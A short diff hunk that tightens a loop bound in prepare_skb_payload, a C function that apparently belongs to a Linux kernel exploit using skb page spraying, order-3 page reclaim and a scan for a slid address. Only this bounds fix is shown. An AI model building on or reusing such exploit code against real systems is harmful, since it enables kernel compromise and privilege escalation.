@@ -347,7 +347,8 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
 
 #ifdef SLIDE_RECLAIM_SCAN_PHASE
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
-    for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
+    for (size_t chunk = 0; chunk + ORDER3_SIZE <= SKB_SEND_SIZE;
+         chunk += ORDER3_SIZE) {
       unsigned char *p = skb_buf + chunk;
       for (size_t off = SLIDE_RECLAIM_SCAN_PHASE;
            off + 0x20 <= ORDER3_SIZE; off += 0x20) {
